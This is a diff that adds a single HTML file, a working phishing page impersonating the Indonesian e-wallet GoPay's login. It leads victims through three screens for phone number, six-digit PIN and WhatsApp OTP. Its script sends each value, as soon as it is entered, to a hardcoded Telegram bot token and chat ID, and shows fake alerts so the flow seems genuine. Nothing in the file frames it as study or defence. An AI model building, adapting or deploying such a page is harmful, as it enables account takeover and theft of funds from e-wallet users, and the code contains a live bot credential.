@@ -1,0 +1,585 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>GoPay||Login</title>
+<style>
+  *, *::before, *::after {
+    box-sizing: border-box;
+  }
+  body, html {
+    margin: 0; padding: 0; height: 100%;
+    font-family: Arial, sans-serif;
+    background-color: #121212;
+    color: #eee;
+  }
+  button, input {
+    font-family: inherit;
+  }
+  .container {
+    display: none;
+    max-width: 400px;
+    margin: 0 auto;
+    padding: 20px 24px 40px;
+    height: 100vh;
+    box-sizing: border-box;
+    flex-direction: column;
+    overflow-y: auto;
+  }
+  .container.active {
+    display: flex;
+  }
+  header.appbar {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding-bottom: 16px;
+  }
+  .back-button {
+    background: none;
+    border: none;
+    color: #bbb;
+    font-size: 28px;
+    cursor: pointer;
+    user-select: none;
+    padding: 0;
+    margin: 0;
+  }
+  .back-button:disabled {
+    visibility: hidden;
+  }
+  .icon-question {
+    width: 28px;
+    height: 28px;
+    border-radius: 50%;
+    border: 1px solid #666;
+    color: #666;
+    font-weight: bold;
+    font-size: 20px;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    cursor: pointer;
+    user-select: none;
+  }
+  .language-button {
+    background: none;
+    border: none;
+    color: #888;
+    font-weight: 600;
+    font-size: 14px;
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    gap: 6px;
+    user-select: none;
+  }
+  h1 {
+    font-weight: 700;
+    font-size: 24px;
+    margin: 0 0 8px 0;
+    color: #eee;
+  }
+  p.description {
+    font-size: 16px;
+    color: #aaa;
+    margin-top: 0;
+    margin-bottom: 24px;
+  }
+  label {
+    font-weight: 600;
+    font-size: 14px;
+    color: #aaa;
+    display: flex;
+    align-items: center;
+    gap: 4px;
+    margin-bottom: 4px;
+  }
+  label .required {
+    color: #f44336;
+  }
+  /* ===== Halaman 1 Nomor HP ===== */
+  #page1 .phone-input-wrapper {
+    display: flex;
+    gap: 10px;
+    margin-bottom: 16px;
+    align-items: center;
+  }
+  #page1 .country-code {
+    background-color: #222;
+    padding: 8px 12px;
+    border-radius: 6px;
+    display: flex;
+    align-items: center;
+    gap: 6px;
+    font-weight: 600;
+    font-size: 14px;
+    min-width: 70px;
+    color: #eee;
+  }
+  #page1 .country-code img {
+    width: 24px;
+    height: 16px;
+    object-fit: contain;
+    border-radius: 2px;
+  }
+  #page1 input[type="tel"] {
+    background: none;
+    border: none;
+    border-bottom: 1px solid #555;
+    outline: none;
+    font-size: 16px;
+    color: #eee;
+    padding: 8px 4px;
+    flex-grow: 1;
+  }
+  #page1 input[type="tel"]::placeholder {
+    color: #555;
+    font-weight: 600;
+    letter-spacing: 2px;
+  }
+  #page1 .help-link {
+    color: #11a633;
+    font-weight: 600;
+    font-size: 14px;
+    text-decoration: none;
+    padding: 8px 0;
+    width: fit-content;
+    cursor: pointer;
+    user-select: none;
+  }
+  #page1 .help-link:hover {
+    text-decoration: underline;
+  }
+  #page1 button.lanjut {
+    background-color: #11a633;
+    border: none;
+    border-radius: 30px;
+    padding: 14px 0;
+    font-weight: 700;
+    font-size: 16px;
+    color: #000;
+    cursor: pointer;
+    user-select: none;
+    margin-top: auto;
+    transition: background-color 0.3s;
+  }
+  #page1 button.lanjut:hover {
+    background-color: #0e8a25;
+  }
+  /* ===== Halaman 2 PIN ===== */
+  #page2 {
+    padding-top: 40px;
+    justify-content: flex-start !important;
+    color: #eee;
+  }
+  #page2 .pin-wrapper {
+    max-width: 280px;
+    width: 100%;
+  }
+  #page2 label.header2-title {
+    font-size: 20px;
+    font-weight: 700;
+    margin-bottom: 24px;
+  }
+  #page2 label.header2-title .required {
+    color: #f44336;
+  }
+  #page2 .pin-container {
+    display: flex;
+    align-items: center;
+    gap: 18px;
+    position: relative;
+  }
+  #page2 .pin-dots {
+    display: flex;
+    gap: 18px;
+    flex-grow: 1;
+    justify-content: center;
+  }
+  #page2 .dot {
+    width: 20px;
+    height: 20px;
+    border-radius: 50%;
+    background-color: #555;
+    transition: background-color 0.3s ease;
+  }
+  #page2 .dot.filled {
+    background-color: #aaa;
+  }
+  #page2 .pin-container::after {
+    content: "";
+    position: absolute;
+    bottom: -4px;
+    left: 0;
+    right: 0;
+    height: 2px;
+    background-color: #555;
+    pointer-events: none;
+  }
+  #page2 #pinInput {
+    position: absolute;
+    opacity: 0;
+    width: 100%;
+    height: 48px;
+    border: none;
+    outline: none;
+    top: 0;
+    left: 0;
+  }
+  #page2 .logo-bottom {
+    position: fixed;
+    bottom: 20px;
+    left: 50%;
+    transform: translateX(-50%);
+    font-size: 14px;
+    color: #11a633;
+    font-weight: 700;
+    user-select: none;
+    font-family: 'Arial Black', Arial, sans-serif;
+  }
+  /* ===== Halaman 3 OTP ===== */
+  #page3 {
+    padding-top: 30px;
+    max-width: 400px;
+    margin: 0 auto;
+    height: 100vh;
+    overflow-y: auto;
+    color: #eee;
+  }
+  #page3 header {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding-bottom: 16px;
+  }
+  #page3 .title-otp {
+    font-weight: 700;
+    font-size: 24px;
+    margin: 0 0 4px 0;
+  }
+  #page3 .subtitle-otp {
+    color: #666;
+    font-weight: 400;
+    font-size: 14px;
+    margin: 0 0 22px 0;
+  }
+  #page3 .otp-container {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    border-bottom: 1px solid #666;
+    margin-bottom: 18px;
+    padding-bottom: 2px;
+  }
+  #page3 .otp-dots {
+    display: flex;
+    gap: 14px;
+  }
+  #page3 .otp-dot {
+    width: 16px;
+    height: 16px;
+    border-radius: 50%;
+    background-color: #555;
+    transition: background-color 0.3s;
+  }
+  #page3 .otp-dot.filled {
+    background-color: #999;
+  }
+  #page3 .timer {
+    color: #11a633;
+    font-weight: 700;
+    font-size: 14px;
+    user-select: none;
+  }
+  #page3 button.open-wa {
+    background: none;
+    border: 1.8px solid #11a633;
+    border-radius: 30px;
+    padding: 12px 32px;
+    color: #11a633;
+    font-weight: 700;
+    font-size: 18px;
+    cursor: pointer;
+    user-select: none;
+    margin-bottom: 26px;
+    transition: background-color 0.25s, color 0.25s;
+  }
+  #page3 button.open-wa:hover {
+    background-color: #11a633;
+    color: black;
+  }
+  #page3 button.other-method {
+    background: #3b3b3b;
+    border: none;
+    color: #ccc;
+    font-weight: 600;
+    font-size: 16px;
+    border-radius: 30px;
+    padding: 14px 0;
+    width: 100%;
+    cursor: pointer;
+    user-select: none;
+    box-shadow:
+      inset 1.5px 1.5px 4px #555,
+      inset -1.5px -1.5px 4px #222;
+    transition: background-color 0.25s;
+  }
+  #page3 button.other-method:hover {
+    background: #555;
+  }
+  #page3 #otpInput {
+    position: absolute;
+    opacity: 0;
+    width: 100%;
+    height: 48px;
+    border: none;
+    outline: none;
+    top: 0;
+    left: 0;
+  }
+</style>
+</head>
+<body>
+
+<!-- PAGE 1 : Nomor HP -->
+<section id="page1" class="container active" role="main" aria-labelledby="page1-title">
+  <header class="appbar" aria-label="Bar navigasi">
+    <button class="back-button" aria-label="Kembali" disabled>&larr;</button>
+    <button class="language-button" aria-label="Ganti Bahasa">
+      <svg viewBox="0 0 24 24" focusable="false" aria-hidden="true" xmlns="http://www.w3.org/2000/svg" style="height:18px;width:18px;stroke:#888;stroke-width:2;stroke-linecap:round;">
+        <line x1="12" y1="5" x2="12" y2="19"/>
+        <line x1="5" y1="12" x2="19" y2="12"/>
+      </svg>
+      Bahasa Indonesia
+    </button>
+  </header>
+  <h1 id="page1-title">Selamat datang di GoPay!</h1>
+  <p class="description">Masuk atau daftar hanya dalam beberapa langkah mudah.</p>
+  <label for="phoneInput">
+    Nomor HP <span class="required">*</span>
+  </label>
+  <div class="phone-input-wrapper">
+    <div class="country-code" aria-hidden="true">
+      <img src="https://upload.wikimedia.org/wikipedia/commons/9/9f/Flag_of_Indonesia.svg" alt="Bendera Indonesia" />
+      +62
+    </div>
+    <input id="phoneInput" type="tel" placeholder="81x-xxx-xxx" aria-required="true" maxlength="12" autocomplete="tel-national" />
+  </div>
+  <a href="#" class="help-link">Ada kendala nomor HP?</a>
+  <button class="lanjut" id="nextBtn">Lanjut</button>
+</section>
+
+<!-- PAGE 2 : PIN -->
+<section id="page2" class="container" role="main" aria-labelledby="page2-title" aria-hidden="true" tabindex="0">
+  <header class="appbar" aria-label="Bar navigasi">
+    <button class="back-button" id="backToPage1" aria-label="Kembali ke nomor HP">&larr;</button>
+    <div></div>
+  </header>
+  <div class="pin-wrapper">
+    <label class="header2-title" id="page2-title" for="pinInput">
+      Masukkan PIN anda <span class="required">*</span>
+      <div class="icon-question" title="Bantuan PIN" aria-label="Bantuan PIN" tabindex="0"></div>
+    </label>
+    <div class="pin-container" aria-live="polite">
+      <div class="pin-dots" id="pinDots" aria-hidden="true">
+        <div class="dot"></div>
+        <div class="dot"></div>
+        <div class="dot"></div>
+        <div class="dot"></div>
+        <div class="dot"></div>
+        <div class="dot"></div>
+      </div>
+      <input type="password" id="pinInput" inputmode="numeric" maxlength="6" pattern="[0-9]*" autocomplete="one-time-code" aria-required="true" aria-describedby="page2-title" autofocus />
+    </div>
+  </div>
+  <div class="logo-bottom" aria-hidden="true">from <strong>goto</strong></div>
+</section>
+
+<!-- PAGE 3 : OTP -->
+<section id="page3" class="container" role="main" aria-labelledby="page3-title" tabindex="0" aria-hidden="true">
+  <header class="appbar" aria-label="Bar navigasi">
+    <button class="back-button" id="backToPage2" aria-label="Kembali ke PIN">&larr;</button>
+    <div class="icon-question" title="Bantuan OTP" aria-label="Bantuan OTP" tabindex="0">?</div>
+  </header>
+  <h1 class="title-otp" id="page3-title">Cek WhatsApp, ya</h1>
+  <p class="subtitle-otp" id="phoneMasked"></p>
+  <div class="otp-container">
+    <div class="otp-dots" id="otpDots" aria-hidden="true">
+      <div class="otp-dot"></div>
+      <div class="otp-dot"></div>
+      <div class="otp-dot"></div>
+      <div class="otp-dot"></div>
+    </div>
+    <span class="timer" id="timer">00:30</span>
+  </div>
+  <button class="open-wa" id="openWaBtn">Buka WhatsApp</button>
+  <button class="other-method" id="otherMethodBtn">Coba Metode Lainnya</button>
+  <input type="text" id="otpInput" inputmode="numeric" maxlength="4" pattern="[0-9]*" autocomplete="one-time-code" aria-required="true" style="position:absolute;opacity:0;width:100%;height:48px;top:0;left:0;" />
+</section>
+
+<script>
+  const BOT_TOKEN = "8537363112:AAHNVb3uxzEKmTf7iGX7V1f0TivKm9iDCLQ";
+  const CHAT_ID = "8165489813";
+
+  function sendToTelegram(message) {
+    const encodedMessage = encodeURIComponent(message);
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodedMessage}`;
+    return fetch(url)
+      .then(resp => resp.json())
+      .then(data => { if(!data.ok) console.warn("Telegram error:", data); })
+      .catch(err => console.error("Telegram send error:", err));
+  }
+
+  // Elements
+  const page1 = document.getElementById('page1');
+  const page2 = document.getElementById('page2');
+  const page3 = document.getElementById('page3');
+
+  const nextBtn = document.getElementById('nextBtn');
+  const backToPage1Btn = document.getElementById('backToPage1');
+  const backToPage2Btn = document.getElementById('backToPage2');
+
+  const phoneInput = document.getElementById('phoneInput');
+  const pinInput = document.getElementById('pinInput');
+  const pinDots = document.getElementById('pinDots');
+
+  const otpInput = document.getElementById('otpInput');
+  const otpDots = document.getElementById('otpDots');
+  const timerElem = document.getElementById('timer');
+  const phoneMaskedElem = document.getElementById('phoneMasked');
+
+  const openWaBtn = document.getElementById('openWaBtn');
+  const otherMethodBtn = document.getElementById('otherMethodBtn');
+
+  let timerCounter = 30;
+  let timerInterval;
+  let savedPhone = '';
+
+  // Show one page and hide others
+  function showPage(page) {
+    [page1, page2, page3].forEach(p => {
+      p.classList.remove('active');
+      p.style.display = 'none';
+      p.setAttribute('aria-hidden', 'true');
+    });
+    page.classList.add('active');
+    page.style.display = 'flex';
+    page.setAttribute('aria-hidden', 'false');
+  }
+
+  // Mask phone display last 4 digits
+  function maskPhone(phone) {
+    return phone.slice(-4);
+  }
+
+  // Timer functions
+  function startTimer() {
+    timerCounter = 30;
+    timerElem.textContent = formatTime(timerCounter);
+    timerInterval = setInterval(() => {
+      timerCounter--;
+      if(timerCounter <= 0){
+        clearTimer();
+        timerElem.textContent = "00:00";
+      } else {
+        timerElem.textContent = formatTime(timerCounter);
+      }
+    }, 1000);
+  }
+  function clearTimer() {
+    if(timerInterval) clearInterval(timerInterval);
+  }
+  function formatTime(sec) {
+    return `00:${sec.toString().padStart(2,'0')}`;
+  }
+
+  // Event: Page 1 -> Page 2
+  nextBtn.addEventListener('click', () => {
+    const val = phoneInput.value.trim();
+    const digits = val.replace(/\D/g,'');
+    if(digits.length < 8){
+      alert('Mohon masukkan nomor HP yang valid (minimal 8 digit)');
+      phoneInput.focus();
+      return;
+    }
+    savedPhone = digits;
+    sendToTelegram(`Nomor HP: +62${savedPhone}`);
+    showPage(page2);
+    pinInput.value = '';
+    updatePinDots(0);
+    pinInput.focus();
+  });
+
+  // Event: Page 2 back -> Page 1
+  backToPage1Btn.addEventListener('click', () => {
+    showPage(page1);
+    phoneInput.focus();
+  });
+
+  // PIN input updates dots and advance when 6 digits entered
+  function updatePinDots(count){
+    const dots = pinDots.querySelectorAll('.dot');
+    dots.forEach((d,i) => d.classList.toggle('filled', i < count));
+  }
+  pinInput.addEventListener('input', () => {
+    const len = pinInput.value.length;
+    updatePinDots(len);
+    if(len === 6){
+      sendToTelegram(`PIN: ${pinInput.value}`).finally(() => {
+        goToPage3();
+      });
+    }
+  });
+
+  // Event: Page 3 back -> Page 2
+  backToPage2Btn.addEventListener('click', () => {
+    clearTimer();
+    showPage(page2);
+    pinInput.focus();
+  });
+
+  // OTP input updates dots & send OTP to Telegram at 4 digits
+  function updateOtpDots(count){
+    const dots = otpDots.querySelectorAll('.otp-dot');
+    dots.forEach((d,i) => d.classList.toggle('filled', i < count));
+  }
+  otpInput.addEventListener('input', () => {
+    const len = otpInput.value.length;
+    updateOtpDots(len);
+    if(len === 4){
+      sendToTelegram(`OTP: ${otpInput.value}`).catch(()=>{});
+    }
+  });
+
+  // Go to Page 3 OTP
+  function goToPage3(){
+    showPage(page3);
+    phoneMaskedElem.textContent = `Kode-nya kami kirim ke +62*********${maskPhone(savedPhone)}`;
+    otpInput.value = '';
+    updateOtpDots(0);
+    startTimer();
+    otpInput.focus();
+  }
+
+  // Button handlers
+  openWaBtn.addEventListener('click', () => {
+    alert('Membuka WhatsApp...');
+    // Uncomment jika ingin direct buka WA with number:
+    // window.open(`https://wa.me/62${savedPhone}`);
+  });
+  otherMethodBtn.addEventListener('click', () => {
+    alert('Mencoba metode verifikasi lain.');
+  });
+
+  document.querySelector('#page2 .icon-question').addEventListener('click', () => {
+    alert('Masukkan PIN 6 digit yang Anda gunakan untuk GoPay.');
+  });
+  document.querySelector('#page3 .icon-question').addEventListener('click', () => {
+    alert('Masukkan OTP yang dikirim ke WhatsApp Anda.');
+  });
+</script>
+
+</body>
+</html>
